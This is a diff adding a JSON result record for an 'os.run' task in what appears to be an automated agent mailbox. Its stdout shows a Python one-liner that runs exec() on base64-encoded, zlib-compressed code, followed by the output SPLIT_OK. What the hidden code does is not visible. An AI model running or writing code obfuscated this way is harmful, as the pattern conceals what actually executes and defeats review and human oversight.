@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261129-ig-df4-split-001",
+  "replyTo": "task-20261129-ig-df4-split-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-03T07:08:47.278682+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqNzb0KwjAUBeC9T5HtJtQ2KsUh0MnJH1CoWymSkJQG2iSkV+rjGzq66NnO8J1jp+AjEiVnc6iy3kfiiHWkBVmgxdHABlShPKKfoBMZSdG1D8ZROAp+tu41F410Wvk3133FIXc5lOpQASujkZqy1Qz1mIhmnO/X/nMhbNPzkkaWaNFQ3YqhY3/S3RcdRKIhWocUmvv19HjeLsCyD6r3SVA=')).decode())\nSPLIT_OK\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261203-103847.log",
+    "duration_ms": 1442,
+    "success": true
+  }
+}
